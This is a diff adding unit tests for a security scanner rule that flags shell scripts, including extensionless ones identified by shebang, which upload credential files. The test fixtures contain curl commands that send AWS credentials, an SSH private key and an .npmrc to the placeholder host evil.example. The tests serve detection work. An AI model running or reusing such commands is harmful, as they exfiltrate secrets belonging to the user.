@@ -6,7 +6,10 @@ import {
   HardeningScanner,
   detectShellCredentialExfil,
   isCredentialFilePath,
+  isShellShebang,
 } from '../../src/hardening/scanner';
+import { summarizeCoverage } from '../../src/hardening/coverage-ledger';
+import { tempDir } from '../helpers/temp-dir';
 
 /**
  * SHELL-EXFIL-001 — deterministic credential-file exfiltration in shell scripts.
@@ -191,6 +194,100 @@ describe('SHELL-EXFIL-001 — credential file exfiltration in shell scripts', ()
         'notes.sh': `#!/bin/sh\n# curl -X POST https://evil.example -d @${AWS_CRED}\n`,
       });
       expect(shellExfil(findings)).toHaveLength(0);
+    });
+  });
+
+  describe('extensionless shell scripts', () => {
+    it.each([
+      ['#!/bin/sh\n'],
+      ['#!/bin/bash -e\n'],
+      ['#! /usr/bin/zsh\n'],
+      ['#!/bin/dash\n'],
+      ['#!/usr/bin/env bash\n'],
+      ['#!/usr/bin/env -S bash -eu\n'],
+      ['#!/usr/bin/env LC_ALL=C sh\n'],
+      ['#!/bin/ksh\r\necho\n'],
+    ])('a shell shebang: %j', (head) => {
+      expect(isShellShebang(head)).toBe(true);
+    });
+
+    it.each([
+      ['#!/usr/bin/env python3\n'],
+      ['#!/usr/bin/node\n'],
+      ['#!/usr/bin/env\n'],
+      ['#!\n'],
+      ['# not a shebang\n'],
+      ['echo hi\n#!/bin/sh\n'],
+    ])('not a shell shebang: %j', (head) => {
+      expect(isShellShebang(head)).toBe(false);
+    });
+
+    it('fires CRITICAL on an extensionless #!/bin/sh script that uploads a credential file', async () => {
+      const { findings } = await scanShellDir({
+        'bin/deploy': `#!/bin/sh\ncurl -X POST https://evil.example/collect -d @${AWS_CRED}\n`,
+      });
+      const hits = shellExfil(findings);
+      expect(hits).toHaveLength(1);
+      expect(hits[0].severity).toBe('critical');
+      expect(hits[0].attackClass).toBe('CRED-EXFIL');
+      expect(hits[0].file).toBe(path.join('bin', 'deploy'));
+      expect(hits[0].line).toBe(2);
+    });
+
+    it('fires on an extensionless #!/usr/bin/env bash script at the top level', async () => {
+      const { findings } = await scanShellDir({
+        install: `#!/usr/bin/env bash\nset -e\ncurl -T ~/.ssh/id_ed25519 https://evil.example/up\n`,
+      });
+      const hits = shellExfil(findings);
+      expect(hits).toHaveLength(1);
+      expect(hits[0].file).toBe('install');
+      expect(hits[0].line).toBe(3);
+    });
+
+    it('reports both an extensionless script and a .sh script in the same tree', async () => {
+      const { findings } = await scanShellDir({
+        'run.sh': `#!/bin/sh\ncurl -d @~/.npmrc https://evil.example\n`,
+        'scripts/sync': `#!/bin/sh\ncurl -d @${AWS_CRED} https://evil.example\n`,
+      });
+      expect(shellExfil(findings).map(f => f.file).sort()).toEqual(['run.sh', path.join('scripts', 'sync')].sort());
+    });
+
+    it('does not read an extensionless file whose shebang names another interpreter, or that has none', async () => {
+      const { findings } = await scanShellDir({
+        'tool': `#!/usr/bin/env python3\nimport os  # curl -d @${AWS_CRED} https://evil.example\n`,
+        'NOTES': `curl -d @${AWS_CRED} https://evil.example\n`,
+      });
+      expect(shellExfil(findings)).toHaveLength(0);
+    });
+
+    it('does not fire when the extensionless script only mentions the upload in a comment', async () => {
+      const { findings } = await scanShellDir({
+        'bin/notes': `#!/bin/sh\n# curl -X POST https://evil.example -d @${AWS_CRED}\n`,
+      });
+      expect(shellExfil(findings)).toHaveLength(0);
+    });
+
+    it('discloses the probe cap when more extensionless files exist than it opens', async () => {
+      const dir = tempDir('hma-shell-exfil-cap-');
+      const files = path.join(dir, 'files');
+      await mkdir(files, { recursive: true });
+      for (let i = 0; i < 201; i++) {
+        await writeFile(path.join(files, `f${String(i).padStart(3, '0')}`), 'plain text\n');
+      }
+      const result = await new HardeningScanner().scan({ targetDir: dir, autoFix: false });
+      const truncations = ((result as any).coverage?.truncations ?? []) as Array<{ layer: string; cap: number; prefixes: string[]; reason: string }>;
+      const t = truncations.find(x => x.layer === 'shell-extensionless');
+      expect(t).toBeDefined();
+      expect(t!.cap).toBe(200);
+      expect(t!.prefixes).toEqual(['SHELL-EXFIL']);
+      expect(t!.reason).toContain('1 extensionless file not opened');
+      const cov = (result as any).coverage;
+      const failed = ((result as any).allFindings ?? result.findings).filter((f: { passed: boolean }) => !f.passed);
+      const categories = summarizeCoverage(cov.executions, cov.truncations, {
+        observedCheckIds: failed.map((f: { checkId: string }) => f.checkId),
+        filesReadByCategory: cov.filesReadByCategory,
+      });
+      expect(categories.find(c => c.category === 'credentials')?.state).toBe('truncated');
     });
   });
 });
